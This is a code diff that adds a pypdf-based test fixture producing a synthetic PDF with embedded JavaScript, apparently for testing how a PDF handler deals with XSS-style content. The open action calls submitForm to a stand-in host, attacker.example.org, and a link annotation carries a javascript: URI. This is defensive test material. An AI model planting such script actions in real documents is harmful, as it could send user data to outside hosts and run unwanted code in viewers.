@@ -65,3 +65,40 @@ def decompression_bomb(expanded_mb: int) -> bytes:
     trailer = b"trailer\n<< /Size %d /Root 1 0 R >>\nstartxref\n%d\n%%%%EOF\n"
     out.write(trailer % (len(objects) + 1, xref))
     return out.getvalue()
+
+
+def javascript_pdf() -> bytes:
+    """A synthetic PDF that tries to run JavaScript on open and via a link (XSS fixture)."""
+    writer = PdfWriter(clone_from=io.BytesIO(text_pdf("Synthetic page with JavaScript inside.")))
+    from pypdf.actions import JavaScript
+
+    writer.add_open_action(
+        JavaScript(
+            "app.alert('pdf-js-executed'); this.submitForm('https://attacker.example.org/');"
+        )
+    )
+    from pypdf.generic import (
+        ArrayObject,
+        DictionaryObject,
+        FloatObject,
+        NameObject,
+        TextStringObject,
+    )
+
+    link = DictionaryObject(
+        {
+            NameObject("/Type"): NameObject("/Annot"),
+            NameObject("/Subtype"): NameObject("/Link"),
+            NameObject("/Rect"): ArrayObject([FloatObject(v) for v in (50, 50, 300, 100)]),
+            NameObject("/A"): DictionaryObject(
+                {
+                    NameObject("/S"): NameObject("/URI"),
+                    NameObject("/URI"): TextStringObject("javascript:alert('link-executed')"),
+                }
+            ),
+        }
+    )
+    writer.add_annotation(page_number=0, annotation=link)
+    out = io.BytesIO()
+    writer.write(out)
+    return out.getvalue()
